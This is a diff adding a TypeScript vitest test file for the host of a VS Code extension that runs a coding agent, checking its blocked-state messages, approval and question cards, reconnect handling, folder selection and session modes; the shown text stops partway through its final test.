@@ -1,0 +1,864 @@
+// The host, without VS Code and without dsh: a stand-in for each. What the panel shows in every state that keeps it
+// from working (PLAN §4.12), and the way from a message sent to its answer and an approval answered.
+import { mkdir, mkdtemp, rm, symlink, writeFile } from 'node:fs/promises'
+import { tmpdir } from 'node:os'
+import { join } from 'node:path'
+import { describe, expect, it } from 'vitest'
+import { fieldbookPaths, parseHealth } from '@fieldbook/shared'
+import { parseHostMessage } from '../../src/shared/bridge.ts'
+import type { ContextChip, PanelState } from '../../src/shared/model.ts'
+import { FolderRefusedError } from '../../src/host/backend/AgentBackend.ts'
+import { FieldbookHost } from '../../src/host/host.ts'
+import type { HostEnvironment, HostSettings, HostSetup } from '../../src/host/host.ts'
+import type { InstallVerdict } from '../../src/host/install/find.ts'
+import { ServerMonitor } from '../../src/host/outcrop/monitor.ts'
+import { FakeBackend } from '../fake-backend.ts'
+
+const SETTINGS: HostSettings = { defaultMode: 'edit', allowFullAccess: false, thinking: false, attachOpenFile: true, attachSelection: true, saveBeforeTurn: true, sendWithEnter: true, showThinking: 'folded', home: '' }
+
+function environment(folder: ReturnType<HostEnvironment['folder']> = { kind: 'ok', path: '/home/you/project' }, settings: Partial<HostSettings> = {}) {
+  const terminals: { name: string; text: string; run: boolean; env: Readonly<Record<string, string>> }[] = []
+  const commands: string[] = []
+  const opened: { path: string; line: number | undefined }[] = []
+  const links: string[] = []
+  const dialogs: { message: string; detail: string; action: string }[] = []
+  let confirmAnswer = false
+  let dialogGate: Promise<void> | undefined
+  const warnings: string[] = []
+  let offered: ContextChip[] = [{ kind: 'file', path: 'src/a.ts' }]
+  let current = folder
+  let chosen: string | undefined
+  let choices = 0
+  let proxy: string | undefined
+  let pick: string | undefined
+  const memory = new Map<string, string | undefined>()
+  let saves = 0
+  const env: HostEnvironment = {
+    folder: () => current,
+    chooseFolder: async () => {
+      choices += 1
+      if (chosen === undefined) return false
+      current = { kind: 'ok', path: chosen, several: true }
+      return true
+    },
+    settings: () => ({ ...SETTINGS, ...settings }),
+    proxy: () => proxy,
+    pickFile: async () => pick,
+    offeredChips: (): ContextChip[] => offered,
+    selection: async () => ({ text: 'const a = 1', language: 'typescript' }),
+    remember: async (key, value) => void memory.set(key, value),
+    recall: (key) => memory.get(key),
+    openFile: async (path, line) => void opened.push({ path, line }),
+    openLink: async (href) => void links.push(href),
+    confirm: async (message, detail, action) => {
+      dialogs.push({ message, detail, action })
+      await dialogGate
+      return confirmAnswer
+    },
+    terminal: (name, text, run, termEnv) => void terminals.push({ name, text, run, env: termEnv }),
+    command: async (id) => void commands.push(id),
+    showLog: () => void commands.push('showLog'),
+    saveAll: async () => void (saves += 1),
+    statusBar: () => undefined,
+    setContext: () => undefined,
+    log: { info: () => undefined, warn: (line: string) => void warnings.push(line), error: () => undefined },
+  }
+  return {
+    env,
+    terminals,
+    commands,
+    opened,
+    links,
+    memory,
+    dialogs,
+    warnings,
+    saves: () => saves,
+    answerDialogs: (answer: boolean) => {
+      confirmAnswer = answer
+    },
+    /** Dialogs stay open until the promise settles. */
+    holdDialogs: (gate: Promise<void> | undefined) => {
+      dialogGate = gate
+    },
+    offer: (chips: ContextChip[]) => {
+      offered = chips
+    },
+    /** The folder the next quick pick chooses (`undefined`: it is dismissed), and how many were shown. */
+    willChoose: (path: string | undefined) => {
+      chosen = path
+    },
+    choices: () => choices,
+    setProxy: (value: string | undefined) => {
+      proxy = value
+    },
+    /** What the next file picker gives. */
+    willPick: (path: string | undefined) => {
+      pick = path
+    },
+    setFolder: (next: ReturnType<HostEnvironment['folder']>) => {
+      current = next
+    },
+  }
+}
+
+const OK: InstallVerdict = { kind: 'ok', record: { version: 1, node: { path: '/n', version: '24.22.3' }, dsh: { root: '/d', version: '0.2.2-rc.5' }, core: { pin: '/p', guard: '/g' }, sandbox: null }, supervisor: { command: '/home/you/.local/bin/fieldbook', args: ['agent', 'serve'] } }
+
+function host(options: { env?: ReturnType<typeof environment>; install?: InstallVerdict; backend?: FakeBackend } = {}) {
+  const env = options.env ?? environment()
+  const backend = options.backend ?? new FakeBackend()
+  const setup: HostSetup = {
+    environment: env.env,
+    paths: (home) => ({ paths: fieldbookPaths(home === '' ? { HOME: '/home/you' } : { FIELDBOOK_HOME: home }), env: { HOME: '/home/you' } }),
+    findInstall: async () => options.install ?? OK,
+    backend: () => backend,
+    monitor: async () => undefined,
+  }
+  return { host: new FieldbookHost(setup), backend, env }
+}
+
+async function until(check: () => boolean, what: string): Promise<void> {
+  const deadline = Date.now() + 3000
+  while (!check()) {
+    if (Date.now() > deadline) throw new Error(`timed out waiting for ${what}`)
+    await new Promise((resolve) => setTimeout(resolve, 5))
+  }
+}
+
+const blocker = (state: PanelState) => state.blocker
+
+describe('what keeps the panel from working, in its words (PLAN §4.12)', () => {
+  it('no folder open: says so, and offers to open one', async () => {
+    const { host: h, env } = host({ env: environment({ kind: 'none' }) })
+    await h.start()
+    expect(blocker(h.state)).toMatchObject({ kind: 'no-folder', title: 'Open a folder to start.', text: 'Fieldbook works on the folder you have open.', actions: [{ id: 'openFolder' }] })
+    await h.handle({ type: 'action', action: 'openFolder' })
+    expect(env.commands).toEqual(['openFolder'])
+    expect(h.state.composer.enabled).toBe(false)
+  })
+
+  it("a folder that isn't trusted: Fieldbook is off there, and says why", async () => {
+    const { host: h, env, backend } = host({ env: environment({ kind: 'untrusted' }) })
+    await h.start()
+    expect(blocker(h.state)).toMatchObject({ kind: 'untrusted', title: "Fieldbook is off in folders you haven't trusted." })
+    expect(blocker(h.state)?.text).toMatch(/^A project's own instructions go straight to the model/)
+    expect(backend.state.kind).toBe('idle')
+    await h.handle({ type: 'action', action: 'manageTrust' })
+    expect(env.commands).toEqual(['manageTrust'])
+  })
+
+  it('a folder trusted while the panel shows: Fieldbook starts there, without being asked again', async () => {
+    const env = environment({ kind: 'untrusted' })
+    const { host: h, backend } = host({ env })
+    h.setVisible(true)
+    await until(() => h.state.blocker?.kind === 'untrusted', 'the blocker')
+    // Something else changes (the editor): nothing starts while the folder is not trusted.
+    h.environmentChanged()
+    expect(backend.state.kind).toBe('idle')
+    env.setFolder({ kind: 'ok', path: '/home/you/project' })
+    h.environmentChanged()
+    await until(() => h.state.blocker === undefined && backend.state.kind === 'ready', 'the start once trusted')
+    expect(h.state.composer.enabled).toBe(true)
+    await h.dispose()
+  })
+
+  it("the agent isn't installed: Install opens a terminal with what to run, for the person to run", async () => {
+    const { host: h, env } = host({ install: { kind: 'not-installed' } })
+    await h.start()
+    expect(blocker(h.state)).toMatchObject({ kind: 'not-installed', title: "The agent isn't installed yet.", actions: [{ id: 'install', label: 'Install' }, { id: 'checkAgain', label: 'Check again' }] })
+    await h.handle({ type: 'action', action: 'install' })
+    expect(env.terminals).toEqual([expect.objectContaining({ run: false, text: expect.stringContaining('setup.sh') })])
+  })
+
+  it('the agent needs another version: says what installs it, without promising what update cannot do yet', async () => {
+    const { host: h } = host({ install: { kind: 'needs-update', installed: '0.2.2-rc.3', wanted: '0.2.2-rc.5' } })
+    await h.start()
+    expect(blocker(h.state)).toMatchObject({
+      kind: 'needs-update',
+      title: "This version of the extension needs DeepSeek Harness 0.2.2-rc.5; Fieldbook's agent has 0.2.2-rc.3.",
+      text: expect.stringContaining("Fieldbook's update command does not move to another version yet."),
+      actions: [{ id: 'checkAgain' }, { id: 'runDoctor' }],
+    })
+  })
+
+  it('looks at the install again when the panel is shown again, and on Check again', async () => {
+    let verdict: InstallVerdict = { kind: 'not-installed' }
+    const env = environment()
+    const backend = new FakeBackend()
+    const h = new FieldbookHost({ environment: env.env, paths: () => ({ paths: fieldbookPaths({ HOME: '/home/you' }), env: { HOME: '/home/you' } }), findInstall: async () => verdict, backend: () => backend, monitor: async () => undefined })
+    h.setVisible(true)
+    await until(() => h.state.blocker?.kind === 'not-installed', 'the blocker')
+    // Installed meanwhile, in a terminal: shown again, the panel starts.
+    verdict = OK
+    h.setVisible(false)
+    h.setVisible(true)
+    await until(() => h.state.blocker === undefined && backend.state.kind === 'ready', 'the start')
+    const second = host({ install: { kind: 'needs-update', installed: '0.2.2-rc.3', wanted: '0.2.2-rc.5' } })
+    await second.host.start()
+    await second.host.handle({ type: 'action', action: 'checkAgain' })
+    expect(blocker(second.host.state)?.kind).toBe('needs-update')
+    await h.dispose()
+  })
+
+  it('an untested combination, and an install that is not complete, say what to do', async () => {
+    const untested = host({ install: { kind: 'untested', installed: '0.3.0', wanted: '0.2.2-rc.5' } })
+    await untested.host.start()
+    expect(blocker(untested.host.state)).toMatchObject({ kind: 'untested-version', text: expect.stringContaining('0.3.0') })
+    const broken = host({ install: { kind: 'broken', message: "Fieldbook's command is missing." } })
+    await broken.host.start()
+    expect(blocker(broken.host.state)).toMatchObject({ kind: 'install-broken', text: "Fieldbook's command is missing." })
+  })
+
+  it('the agent was stopped on purpose: says so, and starts it only when asked', async () => {
+    const { host: h, backend } = host()
+    await h.start()
+    backend.setState({ kind: 'failed', message: 'The agent was stopped (fieldbook agent stop), and Fieldbook does not start it again by itself.', findings: [], code: 'stopped' })
+    expect(blocker(h.state)).toMatchObject({ kind: 'agent-stopped', title: 'The agent is stopped.', actions: [{ id: 'startAgent', label: 'Start the agent' }, { id: 'showLog' }] })
+    await h.handle({ type: 'action', action: 'startAgent' })
+    expect(backend.retried).toBe(1)
+    expect(blocker(h.state)).toBeUndefined()
+    await h.dispose()
+  })
+
+  it('a privacy check failed: the agent is not started, each finding is said, and doctor is offered', async () => {
+    const backend = new FakeBackend()
+    backend.failure = { message: 'The lockdown check failed.', findings: [{ code: 'provider-not-only-outcrop', message: 'Another model provider is configured: deepseek.' }] }
+    const { host: h } = host({ backend })
+    await h.start()
+    expect(blocker(h.state)).toMatchObject({
+      kind: 'agent-failed',
+      title: "Fieldbook won't start the agent: a privacy check failed.",
+      details: ['Another model provider is configured: deepseek.'],
+      actions: [{ id: 'runDoctor' }, { id: 'showLog' }, { id: 'retry' }],
+    })
+    await h.handle({ type: 'action', action: 'retry' })
+    expect(backend.retried).toBe(1)
+    await until(() => h.state.blocker === undefined, 'the blocker to go')
+  })
+
+  it('a folder the session-folder rule refuses: says why, with the rule\'s own words', async () => {
+    const backend = new FakeBackend()
+    backend.createSession = async () => {
+      throw new FolderRefusedError('Fieldbook does not open a session in your home folder itself.')
+    }
+    const { host: h } = host({ backend })
+    await h.start()
+    await h.send('Hello', [])
+    expect(blocker(h.state)).toMatchObject({ kind: 'folder-refused', text: 'Fieldbook does not open a session in your home folder itself.' })
+  })
+
+  it('a refused folder: the connection and the server checks stop, and the blocker stays until another folder is open', async () => {
+    const env = environment({ kind: 'ok', path: '/home/you' })
+    const backends: FakeBackend[] = []
+    const monitors: ServerMonitor[] = []
+    const h = new FieldbookHost({
+      environment: env.env,
+      paths: () => ({ paths: fieldbookPaths({ HOME: '/home/you' }), env: { HOME: '/home/you' } }),
+      findInstall: async () => OK,
+      backend: () => {
+        const backend = new FakeBackend()
+        backend.createSession = async () => {
+          throw new FolderRefusedError('Fieldbook does not open a session in your home folder itself.')
+        }
+        backends.push(backend)
+        return backend
+      },
+      monitor: async () => {
+        const monitor = new ServerMonitor({ serverUrl: 'http://ai-server.local:8080', token: async () => undefined, getHealth: async () => parseHealth({ status: 'ok', service: 'strata' }) })
+        monitors.push(monitor)
+        return monitor
+      },
+    })
+    await h.send('Hello', [])
+    expect(blocker(h.state)?.kind).toBe('folder-refused')
+    expect(backends.map((backend) => backend.disposed)).toEqual([true])
+    // Shown again: still refused, and nothing is started for it.
+    h.setVisible(false)
+    h.setVisible(true)
+    await until(() => h.state.blocker !== undefined, 'the blocker')
+    await h.start()
+    expect(blocker(h.state)?.kind).toBe('folder-refused')
+    expect(backends).toHaveLength(1)
+    expect(monitors).toHaveLength(1)
+    // Another folder: the panel starts again there.
+    env.setFolder({ kind: 'ok', path: '/home/you/project' })
+    h.environmentChanged()
+    await until(() => h.state.blocker === undefined && backends.length === 2, 'the start in the other folder')
+    await h.dispose()
+  })
+
+  it('the connection lost and the agent started again: offers Continue only when the open turn was cut off', async () => {
+    const { host: h, backend } = host()
+    await h.start()
+    await h.send('Hello', [])
+    await until(() => h.state.conversation?.running === false && h.state.conversation.items.some((item) => item.kind === 'summary'), 'the answer')
+    backend.setState({ kind: 'reconnecting', attempt: 1, message: 'connect ECONNREFUSED', retryAt: Date.now() + 2000 })
+    expect(h.state.notices).toEqual([expect.objectContaining({ id: 'agent-reconnecting', text: expect.stringContaining('Trying again in 2 s') })])
+    expect(h.state.agent.state).toBe('reconnecting')
+    // Started again, with no turn running in the open session: nothing was cut off.
+    backend.setState({ kind: 'ready', dshVersion: '0.2.2-rc.5', restarted: true })
+    expect(h.state.notices).toEqual([])
+    // A turn running when dsh stopped: dsh closes it as interrupted when it starts again.
+    const sessionId = h.state.conversation?.sessionId ?? ''
+    backend.record(sessionId, 'turn/start', { turn: 9 })
+    backend.record(sessionId, 'turn/end', { turn: 9, reason: { kind: 'interrupted' } })
+    expect(h.state.notices).toEqual([expect.objectContaining({ id: 'turn-cut-off', actions: [{ id: 'continue', label: 'Continue' }, { id: 'showLog', label: 'Show log' }] })])
+    // dsh takes an empty prompt only after a failure of the server's: here, Continue is a message.
+    await h.handle({ type: 'action', action: 'continue' })
+    expect(backend.prompts.at(-1)?.parts).toEqual([{ type: 'text', text: 'Continue.' }])
+  })
+
+  it('Continue sends the empty prompt dsh continues with, after a failure of the server\'s', async () => {
+    const { host: h, backend } = host()
+    await h.start()
+    await h.newSession()
+    const sessionId = h.state.conversation?.sessionId ?? ''
+    backend.record(sessionId, 'turn/start', { turn: 1 })
+    backend.record(sessionId, 'step/start', { turn: 1, step: 1 })
+    backend.record(sessionId, 'user/message', { content: [{ type: 'text', text: 'Hi' }], source: { kind: 'user' }, role: 'user', id: 'm1' })
+    backend.record(sessionId, 'assistant/attempt', { turn: 1, step: 1 })
+    backend.record(sessionId, 'turn/end', { turn: 1, reason: { kind: 'error', error: { code: 'RATE_LIMIT', message: 'HTTP 429' } } })
+    await h.handle({ type: 'action', action: 'continue' })
+    expect(backend.prompts.at(-1)?.parts).toEqual([])
+  })
+
+  it('Send again, after the server failed a turn: continues it where dsh lets it, and otherwise sends the message again', async () => {
+    const { host: h, backend } = host()
+    await h.start()
+    await h.newSession()
+    const sessionId = h.state.conversation?.sessionId ?? ''
+    const failedTurn = (turn: number, attempt: boolean): void => {
+      backend.record(sessionId, 'turn/start', { turn })
+      backend.record(sessionId, 'step/start', { turn, step: 1 })
+      backend.record(sessionId, 'user/message', { content: [{ type: 'text', text: 'Fix it.' }], source: { kind: 'user' }, role: 'user', id: `m${turn}` })
+      if (attempt) backend.record(sessionId, 'assistant/attempt', { turn, step: 1 })
+      backend.record(sessionId, 'turn/end', { turn, reason: { kind: 'error', error: { code: 'RATE_LIMIT', message: 'HTTP 429', status: 429 } } })
+    }
+    failedTurn(1, true)
+    expect(h.state.status).toMatchObject({ phase: 'done', actions: [{ id: 'sendAgain' }] })
+    await h.handle({ type: 'action', action: 'sendAgain' })
+    expect(backend.prompts.at(-1)?.parts).toEqual([])
+    failedTurn(2, false)
+    await h.handle({ type: 'action', action: 'sendAgain' })
+    expect(backend.prompts.at(-1)?.parts).toEqual([{ type: 'text', text: 'Fix it.' }])
+    await h.dispose()
+  })
+
+  it('offers Continue rather than Send again when none of the person\'s messages is in view, and sends no words of its own for them', async () => {
+    const { host: h, backend } = host()
+    await h.start()
+    await h.newSession()
+    const sessionId = h.state.conversation?.sessionId ?? ''
+    // A turn whose message is before the history shown, ended by the server's limit, with nothing dsh would continue.
+    backend.record(sessionId, 'turn/start', { turn: 4 })
+    backend.record(sessionId, 'turn/end', { turn: 4, reason: { kind: 'error', error: { code: 'RATE_LIMIT', message: 'HTTP 429', status: 429 } } })
+    expect(h.state.status?.actions).toEqual([{ id: 'continue', label: 'Continue' }])
+    const before = backend.prompts.length
+    await h.handle({ type: 'action', action: 'sendAgain' })
+    expect(backend.prompts.length).toBe(before)
+    await h.dispose()
+  })
+
+  it('"Show output" follows what a running command writes, into its card', async () => {
+    const { host: h, backend } = host()
+    await h.start()
+    await h.newSession()
+    const sessionId = h.state.conversation?.sessionId ?? ''
+    backend.record(sessionId, 'turn/start', { turn: 1 })
+    backend.record(sessionId, 'step/start', { turn: 1, step: 1 })
+    backend.record(sessionId, 'tool/call', { turn: 1, step: 1, callId: 'c1', name: 'bash', arguments: JSON.stringify({ command: 'npm test', description: 'Test' }) })
+    backend.record(sessionId, 'job/registered', { jobId: 'bash-1', toolCall: { callId: 'c1' } })
+    const action = h.state.status?.actions.find((one) => one.id === 'showOutput')
+    expect(action).toEqual({ id: 'showOutput', label: 'Show output', target: 'c:1:1:c1' })
+    await h.handle({ type: 'action', action: 'showOutput', target: action?.target })
+    expect(backend.followedJobs).toEqual(['bash-1'])
+    backend.jobOutput('bash-1', ' PASS test/a.test.ts\n')
+    backend.jobOutput('bash-1', ' PASS test/b.test.ts\n')
+    expect(h.state.conversation?.items.find((item) => item.kind === 'tool')).toMatchObject({ following: true, output: ' PASS test/a.test.ts\n PASS test/b.test.ts\n' })
+    // Asked again, it is not followed twice.
+    await h.handle({ type: 'action', action: 'showOutput', target: action?.target })
+    expect(backend.followedJobs).toEqual(['bash-1'])
+    await h.dispose()
+  })
+
+  it('"Run Doctor" runs fieldbook doctor in a terminal, for the Fieldbook home the settings name', () => {
+    const env = environment({ kind: 'ok', path: '/home/you/project' }, { home: '/home/you/fb-home' })
+    const { host: h } = host({ env })
+    h.runDoctor()
+    expect(env.terminals).toEqual([{ name: 'Fieldbook doctor', text: "'/home/you/fb-home/bin/fieldbook' doctor", run: true, env: { FIELDBOOK_HOME: '/home/you/fb-home' } }])
+  })
+
+  it("says that VS Code's proxy is not used for the server: in the panel, and with doctor", () => {
+    const env = environment()
+    const { host: h } = host({ env })
+    expect(h.state.privacy).toEqual([])
+    env.setProxy('http://proxy.example:3128')
+    h.environmentChanged()
+    const note = 'VS Code is set to use a proxy (http://proxy.example:3128). Fieldbook does not use it for your server: the panel and the agent reach your server directly. The agent\'s commands may use the proxies set in your environment.'
+    expect(h.state.privacy).toEqual([note])
+    h.runDoctor()
+    expect(env.terminals.at(-1)).toEqual({ name: 'Fieldbook doctor', text: `printf '%s\\n' '${note.replace(/'/g, "'\\''")}'; '/home/you/.local/bin/fieldbook' doctor`, run: true, env: { FIELDBOOK_VSCODE_PROXY: 'http://proxy.example:3128' } })
+  })
+})
+
+describe('a message, its answer, and an approval, through the host', () => {
+  it("starts a session in the folder, sends the message with its chips, and draws the answer", async () => {
+    const { host: h, backend, env } = host()
+    env.offer([{ kind: 'file', path: 'src/a.ts' }, { kind: 'selection', path: 'src/b.ts', lines: { start: 3, end: 4 } }])
+    await h.start()
+    expect(h.state.composer).toMatchObject({ enabled: true, offered: [{ kind: 'file', path: 'src/a.ts' }, { kind: 'selection', path: 'src/b.ts', lines: { start: 3, end: 4 } }], newSession: { mode: 'edit', thinking: false } })
+    await h.send('What does this do?', [{ kind: 'file', path: 'src/a.ts' }, { kind: 'selection', path: 'src/b.ts', lines: { start: 3, end: 4 } }])
+    expect(backend.created).toEqual([{ cwd: '/home/you/project', mode: 'edit', preset: 'fieldbook', thinking: false }])
+    expect(backend.prompts[0]?.parts).toEqual([
+      { type: 'text', text: 'What does this do?' },
+      { type: 'text', text: '@src/a.ts' },
+      { type: 'text', text: '@src/b.ts#L3-L4\n```typescript\nconst a = 1\n```' },
+    ])
+    expect(env.saves()).toBe(1)
+    await until(() => h.state.conversation?.items.some((item) => item.kind === 'summary') === true, 'the answer')
+    const items = h.state.conversation?.items ?? []
+    expect(items.map((item) => item.kind)).toEqual(['user', 'text', 'summary'])
+    expect(items[0]).toMatchObject({ text: 'What does this do?', chips: [{ kind: 'file', path: 'src/a.ts' }, { kind: 'selection', path: 'src/b.ts', lines: { start: 3, end: 4 } }] })
+    expect(items[1]).toMatchObject({ text: 'You said: What does this do? @src/a.ts @src/b.ts#L3-L4\n```typescript\nconst a = 1\n```', streaming: false })
+    expect(env.memory.get('fieldbook.session:/home/you/project')).toBe(h.state.conversation?.sessionId)
+  })
+
+  it('shows the card for an approval of its own session, answers it once, and only a notice for another folder', async () => {
+    const { host: h, backend, env } = host()
+    await h.start()
+    await h.send('Hello', [])
+    const sessionId = h.state.conversation?.sessionId ?? ''
+    await until(() => h.state.conversation?.running === false && h.state.conversation.items.length > 2, 'the first turn')
+    backend.askApproval(sessionId, 'npm install')
+    const card = h.state.conversation?.items.find((item) => item.kind === 'approval')
+    expect(card).toMatchObject({ kind: 'approval', state: 'waiting', answerable: true, subject: 'npm install', fullAccess: true, reason: 'It needs the network.' })
+    // The page reads the host's state as it is carried: every field has the shape the page checks for.
+    expect(parseHostMessage(JSON.parse(JSON.stringify({ type: 'state', seq: 1, state: h.state })))).toBeDefined()
+    expect(h.state.status).toMatchObject({ phase: 'waiting-you' })
+    // "Allow once" on a card that leaves the sandbox only asks for VS Code's dialog: refused, nothing is answered.
+    await h.handle({ type: 'answerApproval', id: card?.id ?? '', decision: 'allow-once' })
+    expect(backend.answers).toEqual([])
+    expect(env.dialogs.at(-1)).toMatchObject({ message: 'Allow this command to run outside the sandbox?', action: 'Allow once' })
+    expect(env.dialogs.at(-1)?.detail).toContain('npm install')
+    env.answerDialogs(true)
+    await h.handle({ type: 'answerApproval', id: card?.id ?? '', decision: 'allow-once' })
+    expect(backend.answers).toEqual([{ eventId: expect.any(String), decision: 'allowed-once' }])
+    // A second click finds nothing to answer.
+    await h.handle({ type: 'answerApproval', id: card?.id ?? '', decision: 'allow-once' })
+    expect(backend.answers).toHaveLength(1)
+    expect(h.state.conversation?.items.find((item) => item.kind === 'approval')).toMatchObject({ state: 'allowed', answerable: false })
+
+    const other = await backend.createSession({ cwd: '/home/you/other', mode: 'edit', preset: 'fieldbook', thinking: false }, { onSnapshot: () => undefined, onEvent: () => undefined, onStream: () => undefined })
+    backend.askApproval(other.sessionId, 'make deploy')
+    expect(h.state.notices).toEqual([expect.objectContaining({ text: 'A session in /home/you/other is waiting for your OK.', actions: [] })])
+  })
+
+  it('answered here: nothing waits any more, though dsh tells only the other windows it is gone', async () => {
+    const { host: h, backend, env } = host()
+    env.answerDialogs(true)
+    await h.start()
+    await h.send('Hello', [])
+    await until(() => h.state.conversation?.running === false, 'the answer')
+    const first = h.state.conversation?.sessionId ?? ''
+    backend.askApproval(first, 'npm install')
+    const card = h.state.conversation?.items.find((item) => item.kind === 'approval')
+    await h.handle({ type: 'answerApproval', id: card?.id ?? '', decision: 'allow-once' })
+    expect(backend.answers).toEqual([expect.objectContaining({ decision: 'allowed-once' })])
+    expect(h.state.status?.phase).not.toBe('waiting-you')
+    // Another session open: the one answered does not wait for an OK.
+    await h.newSession()
+    expect(h.state.notices).toEqual([])
+  })
+
+  it('answered in another window first: the card here says so, and an answer from here is not sent', async () => {
+    const { host: h, backend, env } = host()
+    env.answerDialogs(true)
+    await h.start()
+    await h.send('Hello', [])
+    await until(() => h.state.conversation?.running === false, 'the answer')
+    const sessionId = h.state.conversation?.sessionId ?? ''
+    const eventId = backend.askApproval(sessionId, 'npm install')
+    const card = h.state.conversation?.items.find((item) => item.kind === 'approval')
+    expect(card).toMatchObject({ answerable: true })
+    backend.answerElsewhere(eventId, 'rejected')
+    expect(h.state.conversation?.items.find((item) => item.kind === 'approval')).toMatchObject({ state: 'denied', answerable: false })
+    await h.handle({ type: 'answerApproval', id: card?.id ?? '', decision: 'allow-once' })
+    expect(backend.answers).toEqual([{ eventId, decision: 'rejected' }])
+    expect(env.dialogs).toEqual([])
+  })
+
+  it("answers the agent's questions with the labels of its own copy, and declines them", async () => {
+    const { host: h, backend } = host()
+    await h.start()
+    await h.newSession()
+    const sessionId = h.state.conversation?.sessionId ?? ''
+    const questions = [
+      { id: 'q1', question: 'Which framework?', detail: undefined, header: 'Tests', options: [{ label: 'vitest', description: undefined }, { label: 'jest', description: 'Older.' }], multiSelect: false, planReview: undefined, intent: undefined },
+      { id: 'q2', question: 'Anything else?', detail: undefined, header: undefined, options: [], multiSelect: false, planReview: undefined, intent: undefined },
+    ]
+    const first = backend.askQuestions(sessionId, questions)
+    const card = h.state.conversation?.items.find((item) => item.kind === 'question')
+    expect(card).toMatchObject({ state: 'waiting', answerable: true, questions: [{ id: 'q1', question: 'Which framework?', options: [{ label: 'vitest' }, { label: 'jest', description: 'Older.' }] }, { id: 'q2' }] })
+    expect(h.state.status?.phase).toBe('waiting-you')
+    // A choice it did not offer, or two for a question that takes one, is not sent.
+    await h.handle({ type: 'answerQuestion', id: card?.id ?? '', answers: [{ id: 'q1', options: [2] }] })
+    await h.handle({ type: 'answerQuestion', id: card?.id ?? '', answers: [{ id: 'q1', options: [0, 1] }] })
+    expect(backend.questionAnswers).toEqual([])
+    await h.handle({ type: 'answerQuestion', id: card?.id ?? '', answers: [{ id: 'q1', options: [1] }, { id: 'q2', options: [], text: '  Use the fake timers.  ' }] })
+    expect(backend.questionAnswers).toEqual([{ eventId: first, answers: [{ id: 'q1', selected: ['jest'] }, { id: 'q2', selected: [], custom: 'Use the fake timers.' }] }])
+    expect(h.state.conversation?.items.find((item) => item.kind === 'question')).toMatchObject({ state: 'answered', answerable: false })
+    const second = backend.askQuestions(sessionId, [questions[0] as (typeof questions)[number]])
+    const next = h.state.conversation?.items.findLast((item) => item.kind === 'question')
+    await h.handle({ type: 'declineQuestion', id: next?.id ?? '' })
+    expect(backend.questionAnswers.at(-1)).toEqual({ eventId: second, declined: expect.stringMatching(/^The user chose not to answer/) })
+    await h.dispose()
+  })
+
+  it("offers to open another session of this folder that waits for an answer, and opens it with its card", async () => {
+    const { host: h, backend } = host()
+    await h.start()
+    await h.send('Hello', [])
+    const first = h.state.conversation?.sessionId
+    const other = await backend.createSession({ cwd: '/home/you/project', mode: 'edit', preset: 'fieldbook', thinking: false }, { onSnapshot: () => undefined, onEvent: () => undefined, onStream: () => undefined })
+    backend.askApproval(other.sessionId, 'make deploy')
+    expect(h.state.notices).toEqual([expect.objectContaining({ text: 'Another session in this folder is waiting for your OK.', actions: [{ id: 'openSession', label: 'Open', target: other.sessionId }] })])
+    // A page can name any session: only one of this folder is opened.
+    await h.handle({ type: 'action', action: 'openSession', target: 'session-of-someone-else' })
+    expect(h.state.conversation?.sessionId).toBe(first)
+    await h.handle({ type: 'action', action: 'openSession', target: other.sessionId })
+    expect(h.state.conversation?.sessionId).toBe(other.sessionId)
+    expect(h.state.conversation?.items.find((item) => item.kind === 'approval')).toMatchObject({ state: 'waiting', answerable: true, subject: 'make deploy' })
+    expect(h.state.notices).toEqual([])
+  })
+
+  it('in a workspace with several folders, asks which one, names it, and moves when another is chosen', async () => {
+    const env = environment({ kind: 'choose', roots: ['/home/you/project', '/home/you/other'] })
+    const { host: h, backend } = host({ env })
+    // Dismissed: the panel says what it needs, with a button that asks again.
+    h.setVisible(true)
+    await until(() => h.state.blocker?.kind === 'choose-folder', 'the blocker')
+    await until(() => env.choices() === 1, 'the quick pick')
+    expect(h.state.blocker).toMatchObject({ title: 'Choose the folder Fieldbook works on.', actions: [{ id: 'chooseFolder', label: 'Choose a folder' }] })
+    expect(backend.state.kind).toBe('idle')
+    env.willChoose('/home/you/other')
+    await h.handle({ type: 'action', action: 'chooseFolder' })
+    await until(() => h.state.blocker === undefined && backend.state.kind === 'ready', 'the start')
+    expect(h.state.folder).toEqual({ path: '/home/you/other', name: 'other', several: true })
+    await h.send('Hello', [])
+    expect(backend.created.at(-1)?.cwd).toBe('/home/you/other')
+    const first = h.state.conversation?.sessionId
+    // Another folder chosen: the session stays in the agent, and the panel moves to the other folder.
+    env.setFolder({ kind: 'ok', path: '/home/you/project', several: true })
+    h.environmentChanged()
+    await until(() => h.state.conversation === undefined, 'the session to close')
+    expect(h.state.folder?.name).toBe('project')
+    await h.send('Hello again', [])
+    expect(backend.created.at(-1)?.cwd).toBe('/home/you/project')
+    expect(h.state.conversation?.sessionId).not.toBe(first)
+    await h.dispose()
+  })
+
+  it('says the sandbox cannot start only when dsh says so, never because a command printed it', async () => {
+    const { host: h, backend } = host()
+    await h.start()
+    await h.newSession()
+    const sessionId = h.state.conversation?.sessionId ?? ''
+    backend.record(sessionId, 'turn/start', { turn: 1 })
+    backend.record(sessionId, 'tool/call', { turn: 1, step: 1, callId: 'c1', name: 'bash', arguments: JSON.stringify({ command: 'echo no sandbox backend is usable', description: 'Echo' }) })
+    backend.record(sessionId, 'tool/result', { turn: 1, step: 1, message: { role: 'tool', toolCallId: 'c1', content: [{ type: 'text', text: 'no sandbox backend is usable' }], isError: false } })
+    expect(h.state.notices.map((notice) => notice.id)).toEqual([])
+    backend.record(sessionId, 'tool/call', { turn: 1, step: 1, callId: 'c2', name: 'bash', arguments: JSON.stringify({ command: 'ls', description: 'List' }) })
+    backend.record(sessionId, 'tool/result', { turn: 1, step: 1, message: { role: 'tool', toolCallId: 'c2', content: [{ type: 'text', text: 'Error' }], isError: true }, error: { name: 'SandboxUnavailableError', code: 'SANDBOX_UNAVAILABLE' } })
+    expect(h.state.notices.map((notice) => notice.id)).toEqual(['no-sandbox'])
+    await h.dispose()
+  })
+
+  it("draws the session's own mode, and says so in red when the panel does not offer it", async () => {
+    const { host: h, backend } = host()
+    await h.start()
+    await h.newSession()
+    const sessionId = h.state.conversation?.sessionId ?? ''
+    expect(h.state.conversation?.mode).toBe('edit')
+    expect(h.state.notices).toEqual([])
+    // Another client switched it to Full access, which this panel does not offer.
+    backend.record(sessionId, 'permission/preset', { preset: 'danger-full-access' })
+    expect(h.state.conversation?.mode).toBe('fullAccess')
